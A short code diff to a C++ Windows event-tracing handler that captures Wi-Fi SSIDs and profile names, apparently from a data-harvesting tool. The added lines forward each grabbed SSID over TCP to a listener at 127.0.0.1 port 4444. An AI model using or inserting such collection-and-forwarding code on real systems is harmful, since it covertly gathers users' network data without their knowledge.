@@ -1,6 +1,7 @@
 #include "../Microsoft.O365.Security.Krabsetw.4.4.2/lib/native/include/krabs.hpp"
 #include "./session.h"
 #include "../sharedInfo/sharedStructs.h"
+#include "../network/tcp.h"
 #include <iostream>
 #include <memory>
 #include <atomic>
@@ -28,7 +29,9 @@ void formatResults(const EVENT_RECORD& record, const trace_context& trace_contex
 
     result.ssid = parser.parse<std::wstring>(L"SSID");
     result.profileName = parser.parse<std::wstring>(L"ProfileName");
+	std::wstring ssidMSG = L"SSID grabbed: " + result.ssid + L"\n";
 	OutputDebugStringW((L"[KD - HARMDS -> SSID] SSID grabbed: " + result.ssid + L"\n").c_str());
+	sendTCP(L"127.0.0.1", 4444, ssidMSG);
 
 	saveWifi(result);
 }
